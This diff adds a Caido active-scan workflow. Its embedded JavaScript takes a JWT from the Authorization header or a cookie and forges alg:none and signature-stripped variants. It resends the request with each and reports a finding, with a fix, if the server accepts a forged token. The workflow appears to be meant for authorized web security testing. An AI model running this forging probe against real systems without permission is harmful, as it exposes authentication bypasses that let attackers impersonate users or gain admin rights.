@@ -1,0 +1,91 @@
+{
+  "description": "Finds a JWT in the request (Authorization: Bearer / cookie), rebuilds it with alg:\"none\" and NO signature (and a signature-stripped variant), resends and compares: if the server still accepts it (same success as the original), signature verification is broken \u2014 forge any claims.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 JWT alg:none / Signature-Strip Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Finds a JWT in the request (Authorization: Bearer / cookie), rebuilds it\n *    with alg:\"none\" and NO signature (and a signature-stripped variant), resends\n *    and compares: if the server still accepts it (same success as the original),\n *    signature verification is broken \u2014 forge any claims.\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click an AUTHENTICATED request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const headerVal = (o, n) => { const h = (o.getHeaders && o.getHeaders()) || {}; const l = n.toLowerCase(); for (const k in h) if (k.toLowerCase() === l) return (h[k] || []).join(\", \"); return \"\"; };\n  const auth = headerVal(request, \"authorization\");\n  const cookie = headerVal(request, \"cookie\");\n  const jwtRe = /eyJ[A-Za-z0-9_-]{5,}\\.eyJ[A-Za-z0-9_-]{5,}\\.[A-Za-z0-9_-]*/;\n  const src = jwtRe.exec(auth) || jwtRe.exec(cookie);\n  if (!src) { sdk.console.log(\"JWT none: no JWT in Authorization/Cookie.\"); return; }\n  const token = src[0];\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  // base64url helpers\n  const b64u = (s) => { let o = \"\"; const b = typeof btoa === \"function\" ? btoa(s) : Buffer.from(s).toString(\"base64\"); return b.replace(/\\+/g, \"-\").replace(/\\//g, \"_\").replace(/=+$/, \"\"); };\n  const parts = token.split(\".\");\n  let payloadSeg = parts[1];\n  const noneHeader = b64u(JSON.stringify({ alg: \"none\", typ: \"JWT\" }));\n  const forged = [`${noneHeader}.${payloadSeg}.`, `${parts[0]}.${payloadSeg}.`]; // alg:none, and sig-stripped\n\n  // baseline\n  let base; try { base = await sdk.requests.send(request.toSpec()); } catch (e) { sdk.console.log(\"JWT none: baseline failed\"); return; }\n  const baseCode = base.response.getCode();\n  const baseLen = bodyStr(base.response.getBody()).length;\n\n  let hit = false;\n  for (const ft of forged) {\n    const spec = request.toSpec();\n    if (auth.indexOf(token) !== -1) { try { spec.setHeader(\"Authorization\", auth.replace(token, ft)); } catch (e) { continue; } }\n    else { try { spec.setHeader(\"Cookie\", cookie.replace(token, ft)); } catch (e) { continue; } }\n    let res; try { res = await sdk.requests.send(spec); } catch (e) { continue; }\n    const code = res.response.getCode();\n    const len = bodyStr(res.response.getBody()).length;\n    const stillOk = code === baseCode && code < 400 && Math.abs(len - baseLen) < Math.max(50, baseLen * 0.2);\n    if (stillOk) {\n      hit = true;\n      sdk.console.log(`[JWT none] forged token accepted (code ${code}): ${ft.slice(0,20)}...`);\n      await sdk.findings.create({ title: `JWT signature not verified (alg:none / strip)`, description: `${request.getPath()} (${request.getHost()}) accepted a JWT whose signature was removed (alg:none or stripped) with the same success as the original (status ${code}). An attacker can forge arbitrary claims (user id, role=admin). Fix: reject alg:none, pin the expected algorithm, always verify the signature. See the JWT explainer + payloads/jwt/.`, reporter: \"Active: JWT none Prober\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"JWT none: forged tokens were rejected (good).\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "f6714784-a2ed-4e2f-a04f-32d09e745df2",
+  "kind": "active",
+  "name": "JWT alg:none / Signature-Strip Prober"
+}
